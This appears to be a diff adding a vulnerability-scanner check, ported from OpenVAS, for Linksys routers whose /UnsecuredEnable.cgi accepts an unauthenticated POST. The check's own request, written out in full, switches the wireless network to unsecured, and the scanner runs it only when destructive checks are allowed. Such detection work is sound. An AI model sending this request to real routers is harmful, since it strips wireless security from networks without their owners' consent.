@@ -1,0 +1,114 @@
+# Linksys UnsecuredEnable.cgi unauthenticated wireless-security change (no CVE)
+#
+# The web interface of several Linksys routers (E900, E1200, E1500, E2500, E3200, E4200, WRT54G2 ...)
+# serves /UnsecuredEnable.cgi without any login. The request applies the "unsecured wireless network"
+# setting and redirects the browser to the posted next_url.
+#
+# This feed CHANGES the configuration of the target (it switches the wireless network to unsecured), so
+# it is tagged `destructive` and only runs when the scan request sets allow_destructive: true. The
+# change is not undone by the feed.
+#
+# Detection (QoD 70):
+#   1. Control: the same POST to a random absent .cgi path must not answer a redirect to our host (a
+#      server redirecting every POST is not reported).
+#   2. POST /UnsecuredEnable.cgi submit_button=UnsecuredEnable&gui_action=Apply&next_url=<random host>.
+#      HTTP 302 whose Location points at the per-run random host proves the setting was accepted
+#      without authentication.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_linksys_devices_multiple_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.812040, GPL-2.0-only). Improvements: per-run next_url instead of the fixed
+# www.example.com, plus the absent-path control.
+uid: d7759200-edc3-46ef-90e1-4b014880e78b
+name: "Linksys UnsecuredEnable.cgi unauthenticated wireless security change"
+description: |
+  Several Linksys routers (E900, E1200, E1500, E2500, E3200, E4200, WRT54G2 and others) accept a request to
+  /UnsecuredEnable.cgi without authentication, which lets a remote attacker switch the wireless network to
+  unsecured.
+
+  This check is destructive, because the request changes the router configuration: it is skipped unless the scan
+  request sets allow_destructive. It first sends the same POST to a random absent CGI to exclude hosts that
+  redirect every request, then posts the UnsecuredEnable form with a random redirect host and reports the device
+  when it answers HTTP 302 to that host. The setting stays applied until an administrator restores it.
+cves: []
+severity: medium
+category: exposure
+confidence_base: 0.30
+tags: [linksys, router, unauthenticated, intrusive, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.linksys.com/"
+  - "OpenVAS/Greenbone NASL 2017/gb_linksys_devices_multiple_vuln.nasl (GPL-2.0-only)"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ host: "noctis" + rand_str(10) + ".invalid", absent: "/noctis" + rand_str(8) + ".cgi" }'
+    store_as: m
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, headers: {}}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: {status: 0, headers: {}}
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{m.absent}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "submit_type=&submit_button=UnsecuredEnable&gui_action=Apply&wait_time=19&next_url={{m.host}}&change_action="
+    store_as: ctl
+
+  - id: gate
+    action: script
+    code: |
+      let l = if type_of(ctl.headers["location"]) == "string" { ctl.headers["location"] } else { "" };
+      ctl.status > 0 && !l.contains(m.host)
+    store_as: control_ok
+
+  - id: apply
+    action: http_request
+    method: POST
+    path: "/UnsecuredEnable.cgi"
+    port: "{{port}}"
+    condition: "control_ok == true"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "submit_type=&submit_button=UnsecuredEnable&gui_action=Apply&wait_time=19&next_url={{m.host}}&change_action="
+    store_as: hit
+
+  - id: verify
+    action: script
+    code: |
+      let l = if type_of(hit.headers["location"]) == "string" { hit.headers["location"] } else { "" };
+      control_ok == true && hit.status == 302 && l.starts_with("http://" + m.host)
+    store_as: vulnerable
+
+  - id: report
+    action: match
+    source: hit.headers.location
+    pattern: "noctis[a-z0-9]+\\.invalid"
+    condition: "vulnerable == true"
+    on_match:
+      stop: true
+      finding:
+        title: "Linksys UnsecuredEnable.cgi accepts an unauthenticated wireless security change"
+        description: "The device accepted the UnsecuredEnable form without authentication and redirected to the host posted in next_url. The unsecured wireless setting was applied."
+        remediation: "Update the router firmware to a release that requires authentication for UnsecuredEnable.cgi, restrict the web interface to the LAN, and check the wireless security settings of the device."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "POST /UnsecuredEnable.cgi answered HTTP {{hit.status}} with Location {{hit.headers.location}}"
